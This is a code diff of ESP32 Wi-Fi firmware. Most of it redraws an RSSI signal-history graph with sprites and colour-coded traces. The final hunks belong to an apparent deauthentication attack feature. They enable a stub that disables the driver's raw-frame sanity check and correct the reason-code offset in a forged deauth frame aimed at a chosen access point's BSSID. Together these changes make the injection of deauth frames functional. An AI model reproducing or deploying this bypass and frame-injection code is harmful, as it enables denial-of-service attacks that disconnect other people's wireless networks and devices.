@@ -2440,9 +2440,9 @@ static float          s_shownDist      = 0.0f;
 // static RSSI line). Bottom stays clear of the touch nav bar, which reserves the
 // screen below y=293 on V2 (320 - TOUCH_NAV_BAR_H), and of the y=304 button tab bar.
 static const int kPlotX0     = 34;    // left edge of trace area
-static const int kPlotX1     = 232;   // right edge (newest sample)
-static const int kPlotY0     = 176;   // top    -> strong signal (kRssiStrong)
-static const int kPlotY1     = 288;   // bottom -> weak signal   (kRssiWeak)
+static const int kPlotX1     = 232;   // right edge (inset from the frame)
+static const int kPlotY0     = 194;   // gap below "Est. Distance"
+static const int kPlotY1     = 284;   // bottom -> weak signal   (kRssiWeak)
 static const int kRssiStrong = -35;   // dBm mapped to kPlotY0
 static const int kRssiWeak   = -100;  // dBm mapped to kPlotY1
 
@@ -2460,6 +2460,20 @@ static int rssiToY(int rssi) {
   const long span = (long)(kRssiStrong - kRssiWeak);   // 65
   const long frac = (long)(kRssiStrong - rssi);        // 0..span
   return kPlotY0 + (int)((frac * (kPlotY1 - kPlotY0)) / span);
+}
+
+static uint16_t rssiTraceColor(int rssi) {
+  if (rssi <= kRssiLost) return TFT_RED;
+  if (rssi >= -55) return GREEN;
+  if (rssi >= -75) return ORANGE;
+  return TFT_RED;
+}
+
+static uint16_t rssiFillColor(int rssi) {
+  if (rssi <= kRssiLost) return 0x4000;
+  if (rssi >= -55) return 0x0320;
+  if (rssi >= -75) return 0x4100;
+  return 0x4000;
 }
 
 static void liveRssiPush(int rssi) {
@@ -2484,57 +2498,120 @@ static bool liveRssiSample(int* out) {
   return found;
 }
 
-static void drawRssiGraph(bool fullFrame) {
-  if (fullFrame) {
-    tft.setTextSize(1);
-    tft.setTextColor(GREEN, TFT_BLACK);
-    tft.setCursor(10, kPlotY0 - 14);
-    tft.print("RSSI history (live)");
-    tft.drawRect(kPlotX0 - 1, kPlotY0 - 1,
-                 (kPlotX1 - kPlotX0) + 2, (kPlotY1 - kPlotY0) + 2, TFT_GRAY);
-    // dBm axis labels aligned to the gridlines drawn below (-50 / -70 / -90).
-    tft.setTextColor(TFT_GRAY, TFT_BLACK);
-    for (int gr = -50; gr >= -90; gr -= 20) {
-      char lb[6]; snprintf(lb, sizeof(lb), "%d", gr);
-      tft.setCursor(2, rssiToY(gr) - 3);
-      tft.print(lb);
+static TFT_eSprite s_rssiPlot(&tft);
+static bool        s_rssiPlotOk = false;
+static int         s_rssiPlotW  = 0;
+static int         s_rssiPlotH  = 0;
+static char        s_lastReadout[16] = "";
+
+static void rssiPlotFree() {
+  if (s_rssiPlotOk) {
+    s_rssiPlot.deleteSprite();
+    s_rssiPlotOk = false;
+  }
+  s_rssiPlotW = s_rssiPlotH = 0;
+}
+
+static bool rssiPlotEnsure(int w, int h) {
+  if (s_rssiPlotOk && s_rssiPlotW == w && s_rssiPlotH == h) return true;
+  rssiPlotFree();
+  for (uint8_t bpp : {16, 8}) {
+    s_rssiPlot.setColorDepth(bpp);
+    if (s_rssiPlot.createSprite(w, h)) {
+      s_rssiPlotOk = true;
+      s_rssiPlotW = w;
+      s_rssiPlotH = h;
+      return true;
     }
   }
+  return false;
+}
 
-  // Clear interior, redraw faint gridlines.
-  tft.fillRect(kPlotX0, kPlotY0, kPlotX1 - kPlotX0, kPlotY1 - kPlotY0, TFT_BLACK);
-  for (int gr = -50; gr >= -90; gr -= 20) {
-    tft.drawFastHLine(kPlotX0, rssiToY(gr), kPlotX1 - kPlotX0, L_Dark);
+static void drawRssiGraph(bool fullFrame) {
+  const int plotW = kPlotX1 - kPlotX0;
+  const int plotH = kPlotY1 - kPlotY0;
+  const uint16_t panel = 0x1082;
+  const bool useSprite = rssiPlotEnsure(plotW, plotH);
+  TFT_eSPI* g = useSprite ? static_cast<TFT_eSPI*>(&s_rssiPlot) : &tft;
+  const int ox = useSprite ? 0 : kPlotX0;
+  const int oy = useSprite ? 0 : kPlotY0;
+
+  auto toY = [&](int rssi) -> int {
+    return rssiToY(rssi) - kPlotY0 + oy;
+  };
+
+  if (fullFrame || !useSprite) {
+    tft.fillRect(0, kPlotY0 - 18, SCREEN_WIDTH, 16, TFT_BLACK);
+    tft.setTextSize(1);
+    tft.setTextColor(ORANGE, TFT_BLACK);
+    tft.setCursor(8, kPlotY0 - 15);
+    tft.print("RSSI");
+    tft.setTextColor(TFT_GRAY, TFT_BLACK);
+    for (int gr = -50; gr >= -90; gr -= 20) {
+      char lb[6];
+      snprintf(lb, sizeof(lb), "%d", gr);
+      tft.setTextDatum(TR_DATUM);
+      tft.drawString(lb, kPlotX0 - 4, rssiToY(gr) - 3, 1);
+    }
+    tft.setTextDatum(TL_DATUM);
+    s_lastReadout[0] = '\0';
   }
 
-  // Trace: oldest on the left, newest at the right edge.
-  int prevX = -1, prevY = -1;
+  g->fillRect(ox, oy, plotW, plotH, panel);
+  for (int gr = -50; gr >= -90; gr -= 20) {
+    g->drawFastHLine(ox, toY(gr), plotW, 0x2945);
+  }
+
+  // Newest sample sits on the last interior pixel, same as the left edge.
+  const int xRight = ox + plotW - 1;
+  const int yTop = oy + 1;
+  const int yBot = oy + plotH - 2;
+  int prevX = -1, prevY = -1, prevRssi = 0;
   for (int k = 0; k < s_rssiHistCount; k++) {
     const int idx  = (s_rssiHistHead - s_rssiHistCount + k + kRssiHistLen) % kRssiHistLen;
     const int rssi = s_rssiHist[idx];
-    const int x    = kPlotX1 - s_rssiHistCount + k;
-    const int y    = rssiToY(rssi);
-    if (prevX >= 0) tft.drawLine(prevX, prevY, x, y, GREEN);
-    else            tft.drawPixel(x, y, GREEN);
-    prevX = x; prevY = y;
+    int x = xRight - (s_rssiHistCount - 1) + k;
+    int y = toY(rssi);
+    if (y < yTop) y = yTop;
+    if (y > yBot) y = yBot;
+    if (x < ox || x > xRight) {
+      prevX = -1;
+      continue;
+    }
+    if (y < yBot) {
+      g->drawFastVLine(x, y + 1, yBot - y, rssiFillColor(rssi));
+    }
+    if (prevX >= 0) g->drawLine(prevX, prevY, x, y, rssiTraceColor(prevRssi));
+    else            g->drawPixel(x, y, rssiTraceColor(rssi));
+    prevX = x;
+    prevY = y;
+    prevRssi = rssi;
+  }
+  if (prevX >= ox && prevX <= xRight) {
+    g->drawPixel(prevX, prevY, rssiTraceColor(prevRssi));
   }
 
-  // Current reading readout — on the title row above the plot, so it never covers
-  // the newest trace samples (which ride near the top-right when signal is strong).
+  if (useSprite) {
+    s_rssiPlot.pushSprite(kPlotX0, kPlotY0);
+  }
+  tft.drawRoundRect(kPlotX0 - 2, kPlotY0 - 2, plotW + 4, plotH + 4, 3, UI_LINE);
+
   const int latest = (s_rssiHistCount > 0)
       ? s_rssiHist[(s_rssiHistHead - 1 + kRssiHistLen) % kRssiHistLen] : 0;
   char buf[16];
-  tft.setTextSize(1);
-  tft.fillRect(150, kPlotY0 - 15, 84, 12, TFT_BLACK);
-  if (s_rssiHistCount > 0 && latest > kRssiLost) {
-    snprintf(buf, sizeof(buf), "%d dBm", latest);
-    tft.setTextColor(ORANGE, TFT_BLACK);
-  } else {
-    snprintf(buf, sizeof(buf), "-- lost --");
-    tft.setTextColor(TFT_RED, TFT_BLACK);
+  const bool lost = !(s_rssiHistCount > 0 && latest > kRssiLost);
+  if (!lost) snprintf(buf, sizeof(buf), "%d dBm", latest);
+  else       snprintf(buf, sizeof(buf), "lost");
+  if (strcmp(buf, s_lastReadout) != 0) {
+    strncpy(s_lastReadout, buf, sizeof(s_lastReadout) - 1);
+    s_lastReadout[sizeof(s_lastReadout) - 1] = '\0';
+    tft.setTextSize(1);
+    tft.setTextDatum(TR_DATUM);
+    tft.setTextColor(lost ? TFT_RED : rssiTraceColor(latest), TFT_BLACK);
+    tft.fillRect(150, kPlotY0 - 17, 82, 12, TFT_BLACK);
+    tft.drawString(buf, kPlotX1, kPlotY0 - 15, 1);
+    tft.setTextDatum(TL_DATUM);
   }
-  tft.setCursor(178, kPlotY0 - 14);
-  tft.print(buf);
 }
 
 // Begin live sampling for the network shown on the detail screen.
@@ -2553,7 +2630,11 @@ static void liveRssiStart(const uint8_t* bssid, int channel, int seedRssi) {
   drawRssiGraph(/*fullFrame=*/true);
 }
 
-static void liveRssiStop() { s_liveActive = false; }
+static void liveRssiStop() {
+  s_liveActive = false;
+  rssiPlotFree();
+  s_lastReadout[0] = '\0';
+}
 
 // Redraw the "Signal %" and "Est. Distance" detail lines from the current live RSSI
 // (y positions match the layout in displayWiFiDetails). Distance is EMA-smoothed; on
@@ -4539,9 +4620,9 @@ static void deautherOpenTarget(int index) {
   drawAttackScreen();
 }
 
-// extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
-//     return 0;
-// }
+extern "C" int ieee80211_raw_frame_sanity_check(int32_t arg, int32_t arg2, int32_t arg3) {
+    return 0;
+}
 
 void wsl_bypasser_send_raw_frame(const uint8_t *frame_buffer, int size) {
     esp_err_t res = esp_wifi_80211_tx(WIFI_IF_AP, frame_buffer, size, false);
@@ -4560,7 +4641,7 @@ void wsl_bypasser_send_deauth_frame(const wifi_ap_record_t *ap_record, uint8_t c
     memcpy(deauth_frame, deauth_frame_default, sizeof(deauth_frame_default));
     memcpy(&deauth_frame[10], ap_record->bssid, 6);
     memcpy(&deauth_frame[16], ap_record->bssid, 6);
-    deauth_frame[24] = 7;
+    deauth_frame[26] = 7;
 
     wsl_bypasser_send_raw_frame(deauth_frame, sizeof(deauth_frame));
 }
